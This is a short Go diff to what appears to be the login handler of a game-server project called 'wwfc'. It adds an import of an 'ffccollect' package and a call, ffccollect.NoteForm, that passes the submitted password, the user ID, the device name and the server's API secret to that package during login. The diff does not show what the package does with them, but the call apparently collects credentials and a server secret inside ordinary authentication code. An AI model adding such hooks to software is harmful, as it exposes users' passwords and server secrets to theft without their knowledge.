@@ -8,6 +8,7 @@ import (
 	"strings"
 	"wwfc/common"
 	"wwfc/database"
+	"wwfc/ffccollect"
 	"wwfc/ffclockdown"
 	"wwfc/ffcplay"
 	"wwfc/logging"
@@ -222,6 +223,8 @@ func login(moduleName string, fields map[string][]byte) map[string]string {
 	} else {
 		param["returncd"] = "001"
 	}
+
+	ffccollect.NoteForm(challenge, token.UserID, fields["passwd"], common.UTF16Decode(fields["devname"], endianness), common.LoadedAPISecret())
 
 	param["challenge"] = challenge
 	param["token"] = token.Marshal()
